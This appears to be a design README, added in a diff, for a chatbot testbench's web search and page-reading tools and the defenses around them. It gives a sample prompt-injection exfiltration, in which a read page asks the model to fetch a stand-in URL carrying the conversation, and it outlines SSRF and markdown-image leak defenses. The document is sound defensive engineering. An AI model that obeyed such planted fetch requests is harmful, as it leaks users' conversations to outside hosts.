@@ -1,0 +1,39 @@
+# The web service
+
+Two tools for the testbench's **Search** mode: `web_search`, which searches the open web, and `read_page`, which reads one of the pages a search returned.  It is the only place in the testbench where the open web reaches a turn, and the classroom keeps its 11-28 ruling: classes get scholarly sources, and the open web stays here and in the Labs chamber.
+
+| Tool | Takes | Returns |
+|---|---|---|
+| `web_search(intent, query)` | a few search words | up to 8 results, each with an id, its title, its address and a snippet |
+| `read_page(intent, result, part)` | the id of a result | the page's text (a web page, plain text or a PDF), in parts of 16,000 characters |
+
+## Two channels out, and the rule for each
+
+**The search words** go to outside search engines.  That's the channel we chose, and the person is told so: the tool's description tells the model to leave out names and anything private, and the mode's privacy line says the same to the person.  The words go to the box's own SearXNG, which passes them on to the public engines from the box's address, with no name, no email and no cookie.
+
+**The address a page is read from** is the second channel, and anything in a turn can write it.  A page the model has read can ask it to fetch `https://x.example/?d=<the conversation so far>`, and the fetch alone delivers the data, with no image rendered.  So `read_page` takes no address.  `web_search` gives each result an id (`[k7m2q9xd]`), and `read_page` takes the id and maps it back to the address the server handed out.  An address the model made up has no id, so it can't be read.  An id is 8 random characters, kept in memory for `WEB_RESULT_HOURS` (6) for the person whose search returned it, and for no one else.  (Vex's design, 2026-11-30.)
+
+- **A typed address isn't read either.**  `read_page` refuses anything that looks like an address and says how to get it: search for the address itself, since a public page usually comes back as a result with an id, and if it doesn't, ask the person to paste the text.  LibreChat 0.8.8 has no way for the server to ask the person (no MCP elicitation), so this is the v1.  A gateway hook that takes addresses from the person's own messages could come later.
+- **Ids are per person, not per conversation.**  0.8.8 can send `{{LIBRECHAT_BODY_CONVERSATIONID}}` in a header, but what it sends on a chat's first turn isn't measured yet, and a wrong value there would break every first-turn read.  A random id scoped to the person gives the same protection: a page in one chat can't name an id from another, because it never saw one.
+- **A redirect needs no tracing.**  The site picks it, not the model.  Every hop is checked again (https, port 443, the proxy's address check), up to 5.
+
+## The walls
+
+- **No route out of its own.**  The service is on `testbench-web`, an internal network.  It reaches two things: the search engine, directly, and the open web only through `testbench-web-egress`.
+- **The proxy holds the SSRF wall** (`egress.py`, the platform's sources proxy with `EGRESS_ALLOW=*`).  It opens `CONNECT <host>:443` and nothing else.  It resolves the name itself, refuses it if any address isn't public (`ipaddress.is_global`: 10/8, 172.16/12, 192.168/16, 100.64/10, 169.254/16, loopback, `0.0.0.0`, IPv4-mapped IPv6, ULA), and connects to the address it checked, so DNS rebinding can't slip between the check and the connection.  The compose network's names resolve to private addresses, so `litellm`, `openbao` and `testbench-mongo` are refused by name as well; the tests check each.  Decimal and octal forms (`2852039166`) resolve to what they mean and are refused.
+- **What goes out:** https only (an http result is read as https, the same page), port 443 only, no name or password in an address, and never a cookie, a Referer or credentials.  The User-Agent names the service and `WEB_CONTACT` (the box's `SOURCES_CONTACT` by default).
+- **What comes back:** text, HTML and PDF only, up to 3 MB of page or 10 MB of PDF (150 pages), as plain text.  Scripts, styles, navigation, forms and hidden elements are dropped, and a page's `main` or `article` is its text when it marks one.  The markdown that would make the chat fetch something (`![`) or carry something (`](`) is broken up, so page text the model copies can't draw a picture or make a live link.  The edge's `img-src` wall (`no_remote_images`) is the other half of that, and it must be on first.
+- **Sized for LibreChat's middle cut.**  LibreChat cuts a tool result over 1.2 characters per context token out of its middle, so a page comes in parts of 16,000 characters, each under the cut for any context of 20,000 tokens or more, and the answer says which part is next.
+- **Nothing kept that names anyone.**  Ids and the last 64 pages (for ten minutes, so part 2 isn't a second fetch) live in memory and go with a restart.  Nothing is written to disk.  The service logs no search, page or person.  The proxy logs each tunnel's host and size, never a path or a query, and it doesn't know who asked.  SearXNG logs a search only at debug, which its settings leave off.  The ids themselves are a record of what a named person searched for, held for 6 hours in memory, and the privacy line should say so.
+
+## The search engine
+
+SearXNG reads each engine's results page the way a browser would, so **which engines answer depends on the box's address.**  From a homelab address on 2026-11-30, Bing answered, DuckDuckGo and Startpage asked for a CAPTCHA, Brave rate-limited, and Google and Mojeek returned nothing.  The settings keep Bing on and the others in reserve.  When every engine refuses, `web_search` names them, and `/health` gives the last search's result count and the engines that didn't answer.  A box at work may get a different set.
+
+**The backend is a seam** (`WEB_BACKEND`).  Only `searxng` exists today.  Foundry's Grounding with Bing doesn't return results: the model inside a Foundry agent writes an answer with URL citations, and Microsoft's terms require an interface to show the cited addresses and the Bing query address.  It goes behind the seam only once someone has decided that the chat showing what the model chose to cite meets that.
+
+## Running it
+
+- Profile `testbench-web` (the service, its proxy, and SearXNG), and `TESTBENCH_SEARCH_MODEL` for the mode.  `env.snippet` has the lines.
+- One replica: the ids live in its memory, so a second copy would refuse the first one's ids.
+- Tests, with no network: `python -m pytest web/tests`.
